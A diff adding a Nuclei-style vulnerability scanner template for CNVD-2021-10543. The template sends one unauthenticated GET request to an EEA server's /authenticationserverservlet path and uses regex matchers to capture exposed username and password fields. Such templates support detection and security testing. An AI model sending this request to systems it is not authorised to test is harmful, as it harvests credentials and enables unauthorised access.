@@ -1,0 +1,34 @@
+id: CNVD-2021-10543
+name: EEA - Information Disclosure
+author: pikpikcu
+severity: high
+description: EEA is susceptible to information disclosure including the username and password.
+tags:
+- cnvd
+- cnvd2021
+- config
+- exposure
+- vuln
+- nuclei
+references:
+- https://www.cnvd.org.cn/flaw/show/CNVD-2021-10543
+info:
+  cwe-id: CWE-200
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /authenticationserverservlet
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    condition: and
+    regex:
+    - (?-ms:<username>(.*?)</username>)
+    - (?-ms:<password>(.*?)</password>)
+  - type: status
+    status:
+    - 200
